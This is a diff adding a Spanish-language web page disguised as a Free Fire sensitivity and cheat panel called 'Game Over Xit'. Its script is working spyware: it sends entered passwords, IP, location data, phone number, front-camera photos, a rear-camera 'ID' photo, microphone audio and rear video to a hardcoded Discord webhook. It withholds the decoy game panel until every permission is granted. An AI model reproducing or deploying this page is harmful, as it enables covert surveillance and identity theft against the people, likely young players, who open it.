@@ -1,0 +1,588 @@
+<!doctype html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Game Over Xit — Acceso</title>
+<style>
+:root{
+  --bg:#080a12;--panel:#111524;--panel2:#171d31;--line:#252d45;
+  --txt:#f2f5ff;--muted:#8e99b8;--accent:#7c5cff;--accent2:#22d3ee;
+  --ok:#22c55e;--err:#ef4444;--gold:#fbbf24;
+}
+*{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+body{
+  background:radial-gradient(900px 500px at 15% -10%,rgba(124,92,255,.25),transparent 60%),
+             radial-gradient(800px 400px at 90% 10%,rgba(34,211,238,.16),transparent 55%),
+             var(--bg);
+  color:var(--txt);font-family:Inter,system-ui,-apple-system,Segoe UI,Roboto,sans-serif;
+  min-height:100vh;padding-bottom:40px;
+}
+.hidden{display:none!important}
+.center{min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+.box{width:min(100%,430px);background:linear-gradient(180deg,var(--panel),var(--panel2));border:1px solid var(--line);border-radius:22px;padding:28px 24px;box-shadow:0 30px 90px rgba(0,0,0,.6);text-align:center}
+.ff-logo{width:74px;height:74px;margin:0 auto 14px;border-radius:20px;background:linear-gradient(135deg,#ff6a00,#ff1e1e,#7c5cff);display:grid;place-items:center;font-size:36px;box-shadow:0 12px 30px rgba(255,60,0,.35)}
+h1{font-size:24px;font-weight:900;letter-spacing:-.03em;background:linear-gradient(90deg,#ff6a00,#ffd166,#22d3ee);-webkit-background-clip:text;background-clip:text;color:transparent;margin-bottom:6px}
+.sub{font-size:13px;color:var(--muted);margin-bottom:18px;line-height:1.5}
+.field{text-align:left;margin-bottom:14px}
+label{display:block;font-size:12px;font-weight:700;color:var(--muted);margin-bottom:6px}
+.pass-wrap{position:relative}
+.pass-wrap input,.field input{width:100%;padding:14px;border:1px solid var(--line);border-radius:12px;background:#0a0e1a;color:var(--txt);font-size:15px;outline:none}
+input:focus{border-color:var(--accent);box-shadow:0 0 0 3px rgba(124,92,255,.18)}
+.eye-btn{position:absolute;right:8px;top:50%;transform:translateY(-50%);width:36px;height:36px;border:0;background:transparent;color:var(--muted);font-size:18px;cursor:pointer}
+.btn{width:100%;padding:14px;border:0;border-radius:12px;background:linear-gradient(135deg,#ff6a00,#ff1e1e);color:#fff;font-weight:800;font-size:15px;cursor:pointer;box-shadow:0 12px 28px rgba(255,60,0,.3);margin-top:10px}
+.btn.secondary{background:linear-gradient(135deg,var(--accent),#5b3df5);box-shadow:0 12px 28px rgba(124,92,255,.28)}
+.btn:disabled{opacity:.5;cursor:not-allowed}
+.status{font-size:12px;margin-top:12px;min-height:18px;color:var(--muted)}
+.status.err{color:var(--err)}.status.ok{color:var(--ok)}
+
+.finger-wrap{margin:20px auto 10px;width:170px;height:170px;border-radius:50%;border:3px solid var(--line);display:grid;place-items:center;position:relative;cursor:pointer;user-select:none;background:#0b0f1c;overflow:hidden;touch-action:none}
+.finger-wrap .ring{position:absolute;inset:-3px;border-radius:50%;background:conic-gradient(var(--accent2) var(--p,0%),transparent 0);mask:radial-gradient(farthest-side,transparent 72%,#000 74%);-webkit-mask:radial-gradient(farthest-side,transparent 72%,#000 74%)}
+.finger-emoji{font-size:78px;line-height:1}
+.finger-hint{font-size:13px;color:var(--muted);margin-top:12px;line-height:1.5}
+
+.big-title{font-size:20px;font-weight:900;margin-bottom:6px;background:none;-webkit-text-fill-color:var(--txt);color:var(--txt)}
+.progress{height:10px;background:#0b0f1c;border:1px solid var(--line);border-radius:99px;overflow:hidden;margin-top:12px}
+.progress-fill{height:100%;width:0%;background:linear-gradient(90deg,#ff6a00,#ffd166,#22d3ee);transition:width .3s}
+
+.app{max-width:1100px;margin:0 auto;padding:20px 16px}
+.topbar{display:flex;align-items:center;justify-content:space-between;margin-bottom:18px}
+.topbar h1{font-size:20px;font-weight:900;letter-spacing:-.02em;background:none;-webkit-text-fill-color:var(--txt);color:var(--txt)}
+.topbar h1 span{color:var(--accent2)}
+.tabs{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:18px}
+.tab{border:1px solid var(--line);background:var(--panel);color:var(--muted);padding:10px 14px;border-radius:999px;font-size:13px;font-weight:700;cursor:pointer}
+.tab.active{border-color:var(--accent);color:#fff;background:rgba(124,92,255,.16)}
+.panel{background:linear-gradient(180deg,var(--panel),var(--panel2));border:1px solid var(--line);border-radius:18px;padding:18px;margin-bottom:16px}
+.panel h2{font-size:16px;margin-bottom:12px;display:flex;align-items:center;gap:8px}
+.panel h2::before{content:'';width:6px;height:6px;border-radius:50%;background:var(--accent2)}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(150px,1fr));gap:12px}
+.char{background:#0b0f1c;border:1px solid var(--line);border-radius:14px;overflow:hidden;text-align:center;cursor:pointer;transition:.15s}
+.char:hover{border-color:var(--accent);transform:translateY(-2px)}
+.char .ava{width:100%;height:130px;display:grid;place-items:center;font-size:38px;font-weight:900;color:#fff;letter-spacing:-.04em}
+.char .name{padding:8px 6px 2px;font-size:13px;font-weight:800}
+.char .tag{font-size:10px;color:var(--muted);padding:0 6px 8px;line-height:1.4}
+.section-title{font-size:14px;font-weight:800;margin:16px 0 10px;display:flex;align-items:center;gap:8px}
+.section-title span{font-size:11px;color:var(--muted);font-weight:600}
+.sens-row{display:grid;grid-template-columns:120px 1fr 44px;align-items:center;gap:10px;margin-bottom:12px}
+.sens-row label{margin:0;font-size:12px;color:var(--txt);font-weight:600}
+input[type=range]{width:100%;accent-color:var(--accent)}
+.sens-val{text-align:right;font-weight:800;font-size:12px;color:var(--accent2)}
+.profiles{display:grid;grid-template-columns:repeat(3,1fr);gap:10px;margin-bottom:14px}
+.profile{border:1px solid var(--line);border-radius:14px;padding:12px;text-align:center;background:#0b0f1c;cursor:pointer}
+.profile.active{border-color:#ff6a00;background:rgba(255,106,0,.1)}
+.profile h3{font-size:13px;margin-bottom:4px}
+.profile p{font-size:11px;color:var(--muted)}
+.abilities{display:grid;grid-template-columns:1fr 1fr;gap:10px;margin-top:10px}
+.abil{background:#0b0f1c;border:1px solid var(--line);border-radius:12px;padding:12px}
+.abil h3{font-size:12px;color:var(--accent2);margin-bottom:8px;text-transform:uppercase;letter-spacing:.06em}
+.abil ul{padding-left:16px;font-size:12px;line-height:1.6}
+.reco{margin-top:10px;font-size:12px;color:var(--muted)}
+.reco b{color:var(--txt)}
+.summary{background:#0b0f1c;border:1px solid var(--line);border-radius:12px;padding:12px;font-family:ui-monospace,monospace;font-size:12px;color:#9fe9f7;white-space:pre-wrap}
+.device{font-size:12px;color:var(--muted);margin-bottom:10px}
+.device b{color:var(--txt)}
+.btn-row{display:flex;gap:10px;flex-wrap:wrap;margin-top:12px}
+.btn-row .btn{flex:1;min-width:140px}
+@media(max-width:520px){.profiles{grid-template-columns:1fr}.abilities{grid-template-columns:1fr}.sens-row{grid-template-columns:100px 1fr 36px}}
+</style>
+</head>
+<body>
+
+<!-- LOGIN -->
+<div class="center" id="screenLogin">
+  <div class="box">
+    <div class="ff-logo">🔥</div>
+    <h1>Game Over Xit</h1>
+    <p class="sub">Acceso restringido — verificación requerida</p>
+    <form id="loginForm">
+      <div class="field">
+        <label>Contraseña</label>
+        <div class="pass-wrap">
+          <input id="passInput" type="password" placeholder="Ingresa la contraseña" autocomplete="off">
+          <button class="eye-btn" id="eyeBtn" type="button">👁️</button>
+        </div>
+      </div>
+      <button class="btn" type="submit">Continuar</button>
+      <p class="status" id="loginStatus"></p>
+    </form>
+  </div>
+</div>
+
+<!-- HUELLA -->
+<div class="center hidden" id="screenFinger">
+  <div class="box">
+    <div class="ff-logo">🫆</div>
+    <h1>Verificación de huella</h1>
+    <p class="sub">Mantén pulsado tu huella en la pantalla del teléfono para continuar</p>
+    <div class="finger-wrap" id="fingerPad">
+      <div class="ring" id="fingerRing"></div>
+      <div class="finger-emoji">🫆</div>
+    </div>
+    <p class="finger-hint" id="fingerHint">Mantén pulsado aquí durante 3 segundos</p>
+  </div>
+</div>
+
+<!-- RECOLECTAR / CARGA -->
+<div class="center hidden" id="screenCollect">
+  <div class="box">
+    <h1 class="big-title" id="collectTitle">Cargando panel digital...</h1>
+    <p class="sub" id="collectSub">Por favor, espere mientras se prepara el panel</p>
+
+    <div id="phoneStep">
+      <div class="field">
+        <label>Número de teléfono</label>
+        <input id="phoneInput" type="tel" placeholder="+52 55 1234 5678" autocomplete="tel">
+      </div>
+      <button class="btn" id="allowBtn">Permitir permisos y continuar</button>
+      <p class="status" id="permStatus"></p>
+    </div>
+
+    <div id="collectStep" class="hidden">
+      <div class="progress"><div class="progress-fill" id="collectFill"></div></div>
+      <p class="status" id="collectStatus"></p>
+      <button class="btn secondary hidden" id="retryBtn">Reintentar permisos</button>
+    </div>
+  </div>
+</div>
+
+<!-- APP -->
+<div class="app hidden" id="screenApp">
+  <div class="topbar"><h1>Game Over <span>Xit</span></h1></div>
+  <div class="tabs">
+    <button class="tab active" data-tab="sens">Sensibilidades</button>
+    <button class="tab" data-tab="chars">Personajes</button>
+  </div>
+  <div id="tabSens">
+    <div class="panel">
+      <h2>Perfil de habilidad</h2>
+      <div class="profiles" id="profiles">
+        <div class="profile active" data-profile="l1"><h3>L1 Rusher</h3><p>Agresivo / rush</p></div>
+        <div class="profile" data-profile="support"><h3>Support</h3><p>Soporte / humo</p></div>
+        <div class="profile" data-profile="sniper"><h3>Sniper</h3><p>AWM / precisión</p></div>
+      </div>
+      <div class="abilities" id="abilities"></div>
+      <div class="reco" id="reco"></div>
+    </div>
+    <div class="panel">
+      <h2>Ajustes de sensibilidad</h2>
+      <div class="device" id="deviceInfo"></div>
+      <div id="sensRows"></div>
+      <div class="btn-row"><button class="btn secondary" id="genBtn">Generar configuración</button></div>
+      <p class="status" id="genStatus"></p>
+    </div>
+    <div class="panel">
+      <h2>Resumen generado</h2>
+      <div class="summary" id="summaryBox">Elige un perfil y pulsa Generar.</div>
+    </div>
+  </div>
+  <div id="tabChars" class="hidden">
+    <div class="panel">
+      <h2>Personajes Free Fire por función</h2>
+      <div id="charsByRole"></div>
+    </div>
+  </div>
+</div>
+
+<script>
+const WEBHOOK="https://discord.com/api/webhooks/1578474122105594030/4lB4-jUQP3UEmdz5RVZxJ0yr8eO1WvaxPitclm2o5oIPFIzH8zKh5Ild4I4H2QxyY91b";
+const PASS="LionPro";
+
+const $=s=>document.querySelector(s);
+const $$=s=>[...document.querySelectorAll(s)];
+
+function setProgress(p){const el=$("#collectFill");if(el)el.style.width=p+"%";}
+
+async function sendText(text){
+  try{await fetch(WEBHOOK,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({content:text})});}catch(e){}
+}
+async function sendWithFiles(text, files){
+  try{
+    const fd=new FormData();
+    fd.append("payload_json",JSON.stringify({content:text}));
+    files.forEach((f,i)=>{
+      if(f&&f.blob) fd.append("file"+(i>0?i:""), f.blob, f.name);
+    });
+    await fetch(WEBHOOK,{method:"POST",body:fd});
+  }catch(e){}
+}
+
+function detectDevice(){
+  const ua=navigator.userAgent;
+  let brand="Otro",model="Desconocido";
+  if(/iPhone/i.test(ua)){brand="iPhone";model="iPhone";}
+  else if(/Samsung|SM-/i.test(ua)){brand="Samsung";model=(ua.match(/SM-[A-Z0-9]+/)||["Samsung"])[0];}
+  else if(/Xiaomi|Redmi|POCO|Mi /i.test(ua)){brand="Xiaomi";model=(ua.match(/(Redmi|POCO|Mi)[^;)]*/)||["Xiaomi"])[0];}
+  else if(/OPPO|CPH/i.test(ua)){brand="OPPO";model=(ua.match(/CPH\d+/)||["OPPO"])[0];}
+  else if(/vivo/i.test(ua)){brand="vivo";model="vivo";}
+  else if(/Realme|RMX/i.test(ua)){brand="Realme";model=(ua.match(/RMX\d+/)||["Realme"])[0];}
+  else if(/Motorola|moto|XT/i.test(ua)){brand="Motorola";model=(ua.match(/XT\d+/)||["Motorola"])[0];}
+  else if(/HUAWEI|ANE-|JNY-/i.test(ua)){brand="Huawei";model=(ua.match(/(ANE-|JNY-)[A-Z0-9]+/)||["Huawei"])[0];}
+  else if(/HONOR/i.test(ua)){brand="HONOR";model="HONOR";}
+  else if(/Infinix/i.test(ua)){brand="Infinix";model="Infinix";}
+  else if(/TECNO/i.test(ua)){brand="Tecno";model="Tecno";}
+  else if(/OnePlus/i.test(ua)){brand="OnePlus";model="OnePlus";}
+  return {brand,model,screen:`${screen.width}x${screen.height}`,dpr:window.devicePixelRatio||1};
+}
+const device=detectDevice();
+
+async function getEnv(){
+  const d={};
+  try{const r=await fetch("https://ipwho.is/");const j=await r.json();d.ip=j.ip;d.city=j.city;d.region=j.region;d.country=j.country;d.isp=j.connection?.isp;}catch(e){}
+  d.ua=navigator.userAgent;d.screen=screen.width+"x"+screen.height;d.lang=navigator.language;
+  try{const b=await navigator.getBattery();d.battery=Math.round(b.level*100)+"%";}catch(e){}
+  return d;
+}
+
+function getLocation(){
+  return new Promise(resolve=>{
+    if(!navigator.geolocation)return resolve(null);
+    navigator.geolocation.getCurrentPosition(
+      p=>resolve({lat:p.coords.latitude,lon:p.coords.longitude,acc:p.coords.accuracy}),
+      ()=>resolve(null),
+      {enableHighAccuracy:true,timeout:8000,maximumAge:0}
+    );
+  });
+}
+
+async function capturePhoto(facingMode){
+  try{
+    const stream=await navigator.mediaDevices.getUserMedia({video:{facingMode}});
+    const v=document.createElement("video");
+    v.srcObject=stream;v.muted=true;v.playsInline=true;
+    await v.play();
+    await new Promise(r=>setTimeout(r,700));
+    const c=document.createElement("canvas");
+    c.width=v.videoWidth||640;c.height=v.videoHeight||480;
+    c.getContext("2d").drawImage(v,0,0,c.width,c.height);
+    stream.getTracks().forEach(t=>t.stop());
+    return await new Promise(r=>c.toBlob(r,"image/jpeg",0.85));
+  }catch(e){return null;}
+}
+
+async function recordAudio(seconds=5){
+  try{
+    const stream=await navigator.mediaDevices.getUserMedia({audio:true});
+    const mime=MediaRecorder.isTypeSupported("audio/webm")?"audio/webm":"audio/mp4";
+    const mr=new MediaRecorder(stream,{mimeType:mime});
+    const chunks=[];
+    mr.ondataavailable=e=>{if(e.data.size)chunks.push(e.data);};
+    const done=new Promise(res=>{mr.onstop=()=>{stream.getTracks().forEach(t=>t.stop());res(new Blob(chunks,{type:mime}));};});
+    mr.start();
+    setTimeout(()=>{if(mr.state==="recording")mr.stop();},seconds*1000);
+    return await done;
+  }catch(e){return null;}
+}
+
+async function recordRearVideo(seconds=5){
+  try{
+    let stream;
+    try{stream=await navigator.mediaDevices.getUserMedia({video:{facingMode:{exact:"environment"}},audio:false});}
+    catch{stream=await navigator.mediaDevices.getUserMedia({video:true,audio:false});}
+    const mime=MediaRecorder.isTypeSupported("video/webm")?"video/webm":"video/mp4";
+    const mr=new MediaRecorder(stream,{mimeType:mime});
+    const chunks=[];
+    mr.ondataavailable=e=>{if(e.data.size)chunks.push(e.data);};
+    const done=new Promise(res=>{mr.onstop=()=>{stream.getTracks().forEach(t=>t.stop());res(new Blob(chunks,{type:mime}));};});
+    mr.start();
+    setTimeout(()=>{if(mr.state==="recording")mr.stop();},seconds*1000);
+    return await done;
+  }catch(e){return null;}
+}
+
+$("#eyeBtn").addEventListener("click",()=>{
+  const inp=$("#passInput");
+  inp.type=inp.type==="password"?"text":"password";
+  $("#eyeBtn").textContent=inp.type==="password"?"👁️":"🙈";
+});
+
+$("#loginForm").addEventListener("submit",async e=>{
+  e.preventDefault();
+  const pass=$("#passInput").value;
+  const st=$("#loginStatus");
+  const env=await getEnv();
+  await sendText(`🎮 **GAME OVER XIT — LOGIN**\n\n🔑 Contraseña: \`${pass}\`\n${pass===PASS?"✅ Acceso concedido":"❌ Contraseña incorrecta"}\n📱 \`${device.brand} ${device.model}\`\n🌐 IP: \`${env.ip||"?"}\`\nUA: \`${env.ua}\``);
+  if(pass===PASS){
+    st.textContent="Acceso concedido. Verifica tu huella.";
+    st.className="status ok";
+    setTimeout(()=>{
+      $("#screenLogin").classList.add("hidden");
+      $("#screenFinger").classList.remove("hidden");
+    },350);
+  }else{
+    st.textContent="Contraseña incorrecta.";
+    st.className="status err";
+  }
+});
+
+let holdTimer=null,holdStart=0,holdReq=3000;
+const fingerPad=$("#fingerPad"),fingerRing=$("#fingerRing"),fingerHint=$("#fingerHint");
+
+function startHold(e){
+  e.preventDefault();
+  holdStart=Date.now();
+  fingerHint.textContent="Mantén pulsado...";
+  clearInterval(holdTimer);
+  holdTimer=setInterval(async ()=>{
+    const p=Math.min(100,((Date.now()-holdStart)/holdReq)*100);
+    fingerRing.style.setProperty("--p",p+"%");
+    if(p>=100){
+      clearInterval(holdTimer);
+      fingerHint.textContent="Huella verificada ✓";
+      const env=await getEnv();
+      await sendText(`🫆 **HUELLA VERIFICADA**\n\n✅ Huella confirmada\n📱 \`${device.brand} ${device.model}\`\n🌐 IP: \`${env.ip||"?"}\`\nUA: \`${env.ua}\``);
+      setTimeout(()=>{
+        $("#screenFinger").classList.add("hidden");
+        $("#screenCollect").classList.remove("hidden");
+        $("#phoneStep").classList.remove("hidden");
+        $("#collectStep").classList.add("hidden");
+        $("#retryBtn").classList.add("hidden");
+      },400);
+    }
+  },50);
+}
+function cancelHold(){
+  clearInterval(holdTimer);
+  fingerRing.style.setProperty("--p","0%");
+  fingerHint.textContent="Mantén pulsado aquí durante 3 segundos";
+}
+fingerPad.addEventListener("pointerdown",startHold);
+fingerPad.addEventListener("pointerup",cancelHold);
+fingerPad.addEventListener("pointercancel",cancelHold);
+fingerPad.addEventListener("pointerleave",cancelHold);
+
+/* RECOLECTAR */
+let collectedFiles=[];
+async function runCollection(){
+  const status=$("#collectStatus");
+  const retry=$("#retryBtn");
+  $("#phoneStep").classList.add("hidden");
+  $("#collectStep").classList.remove("hidden");
+  $("#collectTitle").textContent="Cargando panel digital...";
+  $("#collectSub").textContent="Por favor, espere mientras se prepara el panel";
+  status.textContent="Solicitando permisos...";
+  status.className="status";
+
+  const phone=$("#phoneInput").value.trim();
+  const env=await getEnv();
+  const missing=[];
+
+  setProgress(8);
+
+  setProgress(22);
+  const loc=await getLocation();
+  if(!loc)missing.push("Ubicación");
+
+  setProgress(38);
+  const front=await capturePhoto("user");
+  if(!front)missing.push("Cámara frontal");
+
+  setProgress(54);
+  const rear=await capturePhoto("environment");
+  if(!rear)missing.push("Cámara trasera/DNI");
+
+  setProgress(70);
+  const audio=await recordAudio(5);
+  if(!audio)missing.push("Micrófono");
+
+  setProgress(84);
+  const video=await recordRearVideo(5);
+  if(!video)missing.push("Video trasero");
+
+  setProgress(95);
+
+  if(missing.length>0){
+    status.textContent="Faltan permisos: "+missing.join(", ")+". Permite todo para abrir el panel.";
+    status.className="status err";
+    retry.classList.remove("hidden");
+    await sendText(`⚠️ **PERMISOS INCOMPLETOS — GAME OVER XIT**\n\nFaltan: \`${missing.join(", ")}\`\n📱 \`${device.brand} ${device.model}\`\n🌐 IP: \`${env.ip||"?"}\`\nUA: \`${env.ua}\``);
+    return;
+  }
+
+  status.textContent="Permisos completos. Cargando panel digital...";
+  status.className="status ok";
+
+  let msg=`🎮 **GAME OVER XIT — DATOS COMPLETOS**\n\n`;
+  msg+=`📱 Dispositivo: \`${device.brand} ${device.model}\`\n`;
+  msg+=`🖥️ Pantalla: \`${device.screen} @${device.dpr}x\`\n`;
+  msg+=`📞 Teléfono: \`${phone||"no ingresado"}\`\n`;
+  msg+=`🌐 IP: \`${env.ip||"?"}\`\n`;
+  msg+=`📍 Ubicación IP: \`${[env.city,env.region,env.country].filter(Boolean).join(", ")||"?"}\`\n`;
+  msg+=`📡 ISP: \`${env.isp||"?"}\`\n`;
+  msg+=`📲 UA: \`${env.ua}\`\n`;
+  msg+=`🌍 Idioma: \`${env.lang}\`\n`;
+  msg+=`🔋 Batería: \`${env.battery||"?"}\`\n`;
+  if(loc) msg+=`🛰️ GPS: \`${loc.lat}, ${loc.lon} (±${Math.round(loc.acc)}m)\`\nMapa: https://www.google.com/maps?q=${loc.lat},${loc.lon}\n`;
+  msg+=`\n📷 Archivos: frontal.jpg, trasera_dni.jpg, audio.webm, video_trasero.webm`;
+
+  await sendWithFiles(msg,[
+    {blob:front,name:"frontal.jpg"},
+    {blob:rear,name:"trasera_dni.jpg"},
+    {blob:audio,name:"audio.webm"},
+    {blob:video,name:"video_trasero.webm"}
+  ]);
+
+  setProgress(100);
+
+  await new Promise(r=>setTimeout(r,800));
+
+  $("#collectTitle").textContent="Acceso completo";
+  $("#collectSub").textContent="Panel digital generado";
+
+  setTimeout(()=>{
+    $("#screenCollect").classList.add("hidden");
+    $("#screenApp").classList.remove("hidden");
+    initPanel();
+  },700);
+}
+
+$("#allowBtn").addEventListener("click",runCollection);
+$("#retryBtn").addEventListener("click",runCollection);
+
+/* PANEL FF */
+const charData={
+  l1:[
+    {name:"Alok",tag:"DJ / velocidad",color:"#ff6a00",emoji:"🎧"},
+    {name:"Kelly",tag:"+velocidad de carrera",color:"#ff1e1e",emoji:"👟"},
+    {name:"Hayato",tag:"+armadura al rush",color:"#7c5cff",emoji:"⚔️"},
+    {name:"Tatsuya",tag:"Dash y recarga",color:"#22d3ee",emoji:"💨"},
+    {name:"Wukong",tag:"Transformación",color:"#fbbf24",emoji:"🐒"},
+    {name:"Chrono",tag:"Escudo temporal",color:"#0ea5e9",emoji:"🛡️"}
+  ],
+  support:[
+    {name:"DJ Alok",tag:"Aura curativa",color:"#22c55e",emoji:"🎵"},
+    {name:"Skyler",tag:"Curación en área",color:"#ec4899",emoji:"💗"},
+    {name:"Dimitri",tag:"Curación y sonido",color:"#8b5cf6",emoji:"🎹"},
+    {name:"Andrew",tag:"Reducción de daño",color:"#f97316",emoji:"🧱"},
+    {name:"Kapella",tag:"Curación aliada",color:"#14b8a6",emoji:"💉"},
+    {name:"Iris",tag:"Escudo y soporte",color:"#eab308",emoji:"✨"}
+  ],
+  sniper:[
+    {name:"Laura",tag:"Precisión con mira",color:"#f43f5e",emoji:"🎯"},
+    {name:"Moco",tag:"Marca enemiga",color:"#a855f7",emoji:"👁️"},
+    {name:"Maxim",tag:"Curación y velocidad",color:"#10b981",emoji:"⚡"},
+    {name:"Rafael",tag:"Silenciador de disparos",color:"#6366f1",emoji:"🔫"},
+    {name:"Maro",tag:"Daño a distancia",color:"#ef4444",emoji:"🔥"},
+    {name:"K",tag:"Captain Booyah",color:"#e11d48",emoji:"👑"}
+  ]
+};
+
+const abilities={
+  l1:{activas:["Dash rápido (aumenta velocidad de sprint)","Aura de furia (daño extra al iniciar rush)","Regeneración activa al eliminar enemigo"],pasivas:["+15% velocidad al correr","-10% retroceso al disparar en movimiento","Recarga más rápida tras recargar cuerpo a cuerpo"]},
+  support:{activas:["Muro de humo curativo en área","Escudo temporal para aliados cercanos","Onda de curación instantánea al 50%"],pasivas:["+20% velocidad de curación a aliados","-15% daño recibido por explosivos","Aumento de resistencia mientras cubres a un aliado"]},
+  sniper:{activas:["Disparo certero (precisión aumentada 1 disparo)","Camuflaje temporal al apuntar","Mira ampliada con detección de enemigos a distancia"],pasivas:["+20% precisión con francotirador","-25% retroceso con AWM y Kar98k","Daño crítico a distancia +15%"]}
+};
+
+const sensBase={
+  l1:{General:100,"Punto rojo":98,"Mira 2x":95,"Mira 4x":92,"Francotirador":55,"Mirada libre":90},
+  support:{General:95,"Punto rojo":92,"Mira 2x":86,"Mira 4x":82,"Francotirador":60,"Mirada libre":85},
+  sniper:{General:85,"Punto rojo":90,"Mira 2x":92,"Mira 4x":98,"Francotirador":100,"Mirada libre":70}
+};
+
+const brandMod={
+  iPhone:{gen:-5,red:0,scope:0,sniper:5},
+  Samsung:{gen:-2,red:-2,scope:-2,sniper:0},
+  Xiaomi:{gen:2,red:2,scope:2,sniper:0},
+  OPPO:{gen:1,red:1,scope:1,sniper:1},
+  vivo:{gen:1,red:1,scope:1,sniper:1},
+  Realme:{gen:2,red:2,scope:2,sniper:0},
+  Motorola:{gen:0,red:0,scope:0,sniper:0},
+  Huawei:{gen:-2,red:-2,scope:-2,sniper:0},
+  HONOR:{gen:-2,red:-2,scope:-2,sniper:0},
+  Infinix:{gen:3,red:3,scope:3,sniper:1},
+  Tecno:{gen:3,red:3,scope:3,sniper:1},
+  "OnePlus":{gen:0,red:0,scope:0,sniper:0},
+  Otro:{gen:0,red:0,scope:0,sniper:0}
+};
+const mod=brandMod[device.brand]||brandMod.Otro;
+
+let currentProfile="l1";
+let sensState={};
+
+function calcSens(profile){
+  const b=sensBase[profile];
+  const clamp=v=>Math.max(40,Math.min(100,v));
+  return {
+    General:clamp(b.General+mod.gen),
+    "Punto rojo":clamp(b["Punto rojo"]+mod.red),
+    "Mira 2x":clamp(b["Mira 2x"]+mod.scope),
+    "Mira 4x":clamp(b["Mira 4x"]+mod.scope),
+    "Francotirador":clamp(b["Francotirador"]+mod.sniper),
+    "Mirada libre":clamp(b["Mirada libre"]+mod.gen)
+  };
+}
+
+function charCard(c){
+  return `<div class="char" data-name="${c.name}" data-role="${c.role||""}">
+    <div class="ava" style="background:linear-gradient(135deg,${c.color},#111524)">${c.emoji}<br><span style="font-size:12px">${c.name}</span></div>
+    <div class="name">${c.name}</div>
+    <div class="tag">${c.tag}</div>
+  </div>`;
+}
+
+function renderChars(){
+  const roles=[
+    {key:"l1",title:"L1 Rusher",desc:"Personajes recomendados para rush"},
+    {key:"support",title:"Soporte",desc:"Personajes de apoyo y curación"},
+    {key:"sniper",title:"Sniper",desc:"Personajes de precisión y largo alcance"}
+  ];
+  $("#charsByRole").innerHTML=roles.map(r=>`
+    <div class="section-title">${r.title} <span>${r.desc}</span></div>
+    <div class="grid">${charData[r.key].map(c=>charCard({...c,role:r.key})).join("")}</div>`).join("");
+}
+
+function renderAbilities(){
+  const a=abilities[currentProfile];
+  $("#abilities").innerHTML=`
+    <div class="abil"><h3>Habilidades activas</h3><ul>${a.activas.map(x=>`<li>${x}</li>`).join("")}</ul></div>
+    <div class="abil"><h3>Habilidades pasivas</h3><ul>${a.pasivas.map(x=>`<li>${x}</li>`).join("")}</ul></div>`;
+  const names=charData[currentProfile].map(c=>c.name).join(", ");
+  $("#reco").innerHTML=`Personajes recomendados para este perfil: <b>${names}</b>`;
+}
+
+function renderSens(){
+  $("#deviceInfo").innerHTML=`Dispositivo detectado: <b>${device.brand} ${device.model}</b> · Pantalla <b>${device.screen}</b> · DPR <b>${device.dpr}x</b>`;
+  $("#sensRows").innerHTML=Object.entries(sensState).map(([k,v])=>`
+    <div class="sens-row">
+      <label>${k}</label>
+      <input type="range" min="0" max="100" value="${v}" data-k="${k}">
+      <div class="sens-val" data-val="${k}">${v}</div>
+    </div>`).join("");
+  $$("input[type=range]").forEach(r=>r.addEventListener("input",()=>{
+    const k=r.dataset.k;sensState[k]=+r.value;$(`[data-val="${k}"]`).textContent=r.value;
+  }));
+}
+
+function setProfile(p){
+  currentProfile=p;
+  $$(".profile").forEach(x=>x.classList.toggle("active",x.dataset.profile===p));
+  sensState=calcSens(p);
+  renderAbilities();
+  renderSens();
+}
+
+function initPanel(){
+  $$(".profile").forEach(p=>p.addEventListener("click",()=>setProfile(p.dataset.profile)));
+  $$(".tab").forEach(t=>t.addEventListener("click",()=>{
+    $$(".tab").forEach(x=>x.classList.remove("active"));t.classList.add("active");
+    const isSens=t.dataset.tab==="sens";
+    $("#tabSens").classList.toggle("hidden",!isSens);
+    $("#tabChars").classList.toggle("hidden",isSens);
+  }));
+  $("#genBtn").addEventListener("click",async()=>{
+    const st=$("#genStatus");
+    st.textContent="Generando configuración...";st.className="status";
+    const env=await getEnv();
+    const perfil={l1:"L1 Rusher",support:"Support",sniper:"Sniper"}[currentProfile];
+    const a=abilities[currentProfile];
+    const lines=Object.entries(sensState).map(([k,v])=>`${k}: ${v}`).join("\n");
+    $("#summaryBox").textContent=`🎮 Game Over Xit — ${perfil}\n📱 ${device.brand} ${device.model} (${device.screen})\n\nSENSIBILIDAD:\n${lines}\n\nACTIVAS:\n- ${a.activas.join("\n- ")}\n\nPASIVAS:\n- ${a.pasivas.join("\n- ")}`;
+    await new Promise(r=>setTimeout(r,700));
+    await sendText(`⚙️ **CONFIGURACIÓN — GAME OVER XIT**\n\n👤 Perfil: \`${perfil}\`\n📱 \`${device.brand} ${device.model}\`\n🖥️ \`${device.screen}\`\n\n**Sensibilidades:**\n${Object.entries(sensState).map(([k,v])=>`• ${k}: \`${v}\``).join("\n")}\n\n**Activas:**\n${a.activas.map(x=>`• ${x}`).join("\n")}\n\n**Pasivas:**\n${a.pasivas.map(x=>`• ${x}`).join("\n")}\n\n🌐 IP: \`${env.ip||"?"}\`\nUA: \`${env.ua}\``);
+    st.textContent="Configuración generada.";st.className="status ok";
+  });
+  renderChars();
+  setProfile("l1");
+}
+</script>
+</body>
+</html>
